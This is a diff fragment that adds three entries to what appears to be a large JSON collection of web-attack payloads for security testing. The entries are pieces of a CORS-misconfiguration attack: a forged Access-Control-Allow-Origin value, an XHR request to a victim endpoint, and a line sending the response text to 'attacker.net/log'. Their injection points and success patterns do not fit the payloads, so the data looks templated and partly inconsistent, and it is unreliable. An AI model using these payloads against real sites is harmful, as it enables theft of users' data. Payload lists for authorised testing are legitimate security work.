@@ -57627,5 +57627,38 @@
       "expected_status_code": 200,
       "success_regex": "Index of|exception|debug|server"
     }
+  },
+  {
+    "payload_id": "OWP-474901",
+    "vulnerability_category": "Security Misconfiguration",
+    "target_technology": "Generic",
+    "injection_point": "query_parameter",
+    "payload_string": "Access-Control-Allow-Origin: http://trusted.victim.example.com",
+    "validation": {
+      "expected_status_code": 200,
+      "success_regex": "Index of|exception|debug|server"
+    }
+  },
+  {
+    "payload_id": "OWP-474902",
+    "vulnerability_category": "Security Misconfiguration",
+    "target_technology": "Generic",
+    "injection_point": "query_parameter",
+    "payload_string": "req.open('get', 'https://victim.example.com/endpoint', true);",
+    "validation": {
+      "expected_status_code": 200,
+      "success_regex": "Index of|exception|debug|server"
+    }
+  },
+  {
+    "payload_id": "OWP-474903",
+    "vulnerability_category": "Security Misconfiguration",
+    "target_technology": "Generic",
+    "injection_point": "query_parameter",
+    "payload_string": "location = '//attacker.net/log?key=' + encodeURIComponent(this.responseText);",
+    "validation": {
+      "expected_status_code": 200,
+      "success_regex": "Index of|exception|debug|server"
+    }
   }
 ]
